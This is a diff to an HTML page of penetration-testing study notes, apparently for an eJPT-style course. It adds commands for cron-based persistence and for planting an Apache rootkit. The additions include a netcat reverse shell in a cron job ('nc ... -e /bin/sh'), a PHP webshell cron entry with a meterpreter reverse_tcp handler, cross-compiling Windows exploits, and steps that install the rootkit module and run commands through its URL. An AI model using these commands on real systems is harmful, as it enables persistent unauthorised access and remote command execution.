@@ -657,6 +657,7 @@
             <li><h3>Meterpreter Fundamentals</h3></li>
             <li><h3>Upgrading Command Shells to Meterpreter Shells</h3></li>
                 <p>One way is to use shell_to_meterpreter module in Metasploit</p>
+                <p>use this method session -u 1</p>
             <li><h3>Windows Post-Exploitation Modules</h3></li>
             <li><h3>Windows Privilege Escalation: Bypassing UAC</h3></li>
             <li><h3>Windows Privilege Escalation: Token Impersonation with Incognito</h3></li>
@@ -760,9 +761,23 @@
                     <li>Cron Jobs</li>
                         <p>We can add a cron job using crontab -e</p>
                         <p>We can we the cron jobs using crontab -l</p>
-                        
+                        <p>Not safe, But we can ran a netcat listaner in cronjobs</p>
+                        <p class="code">* * * * * nc 192.172.17.2 1234 -e /bin/sh</p>
+                        <p>Start listaner using</p>
+                        <p class="code">nc -nvlp 1234</p>
+                        <p>The safe way is to use the webshell.php in cronjob to execute</p>
+                        <p>Add this cronjob using crontab -e</p>
+                        <p class="code">* * * * * php -f /var/www/html/backup.php</p>
+                        <p>Set a meterpreter listaner</p>
+                        <p class="code">
+                            use multi/handler
+                            set payload php/meterpreter/reverse_tcp
+                            set LHOST, LPORT
+                            run
+                        </p>
                 </ol>
             <li><h3>Port Scanning and Enumeration with Armitage</h3></li>
+                <p>Armitage is the GUI version of Metasploit</p>
             <li><h3>Exploitation and Post-Exploitation with Armitage</h3></li>
         </ol>
     <h2>Exploitation</h2>
@@ -774,6 +789,10 @@
             <li><h3>Searching Exploits with SearchSploit</h3></li>
             <li><h3>Fixing Exploits</h3></li>
             <li><h3>Cross-Compiling Exploits</h3></li>
+                <p>Install ming1-w64</p>
+                <p class="code">sudo apt install mingw-w64</p>
+                <p>For compiling the exploit for windows target</p>
+                <p class="code">i686-w64-mingw32-gcc expoit_code.c -o exploit -lws2_32</p>
             <li><h3>Netcat Fundamentals</h3></li>
             <li><h3>Bind Shells</h3></li>
             <li><h3>Reverse Shells</h3></li>
@@ -824,6 +843,7 @@
             <li><h3>Dumping and Cracking Linux Password Hashes</h3></li>
             <li><h3>Pivoting</h3></li>
             <li><h3>Clearing Your Tracks on Windows</h3></li>
+                
             <li><h3>Clearing Your Tracks on Linux</h3></li>
         </ol>
     <h2>Social Engineering</h2>
@@ -855,7 +875,7 @@
             <li><h3>AI, ML, and LLMs Explained</h3></li>
             <li><h3>Generative AI Concepts</h3></li>
             <li><h3>Understanding Models and Tokens</h3></li>
-            <li><h3>Understanding Prompts &amp; Context</h3></li>
+            <li><h3>Understanding Prompts & Context</h3></li>
             <li><h3>Understanding Inference in Generative AI and LLMs</h3></li>
             <li><h3>Popular AI Tools and Frameworks for Security Professionals</h3></li>
             <li><h3>Ethics, Limitations, and Responsible AI Use in Offensive Security</h3></li>
@@ -899,8 +919,41 @@
         <h3>Cross-Platform Compilation Tools and usage</h3>
             <p>Install the dependencies</p>
             <p class="code">sudo apt install mingw-w64 make cmake wine</p>
+        <h3>Rootkit</h3>
+            <p>Scan the service using nmap</p>
+            <p class="code">nmap -Pn -n -p- -sS -sV -T4 192.168.18.2 -oX nmap_all_tcp.xml</p>
+            <p>The target should be running apache</p>
+            <p>Get a initial access</p>
+            <p>The target should be install apache2-dev </p>
+            <p class="code">sudo apt-get install apache2-dev</p>
+            <p>We have to compile the rootkit on target so</p>
+            <p>Get the rootkit on target</p>
+            <p class="code">git clone https://github.com/ChristianPapathanasiou/apache-rootkit.git</p>
+            <p>Compress the rootkit for tranfer</p>
+            <p class="code">tar cvzf rootkit.tar.gz apache-rootkit</p>
+            <p>Upload the rootkit to the target</p>
+            <p>Decompress the tar file</p>
+            <p class="code">tar xzvf rootkit.tar.gz</p>
+            <p>Compile it using apxs</p>
+            <p class="code">apxs -c -i mod_authg.c</p>
+            <p>Now we need to edit the file apache2.conf in meterpreter</p>
+            <p class="code">edit /etc/apache2/apache2.conf</p>
+            <p>Now add the configuration to the file</p>
+            <p class="code">LoadModule authg_module /usr/lib/apache2/modules/mod_authg.so
+                            <Location /authg>
+                            SetHandler authg
+                            </Location>
+            </p>
+            <p>Restart the apache2</p>
+            <p class="code">systemctl restart apache2</p>
+            <p>Now go to this url</p>
+            <p class="code">http://192.168.18.2/authg?c=id</p>
+            <p>We can inject command to the url and see the result. But for a shell we can use commix</p>
+            <p class="code">commix -u http://192.168.18.2/authg?c=id</p>
+            <p>Reference : <a href="https://hackersploit.org/linux-red-team-defense-evasion-apache2-rootkit/">hackersploit</a></p>
     <h1>Reference</h1>
     <ol>
+        <img src="images/ejpt_cheatsheet1.png" alt="">
         <li><a href="https://infosecwriteups.com/a-beginners-guide-to-dns-reconnaissance-part-1-6cd9f502db7d">infosecwriteups.com</a></li>
         <li><a href="https://cybelangel.com/blog/google-dorks-cheat-sheet-2026/">cybelangel.com</a></li>
     </ol>
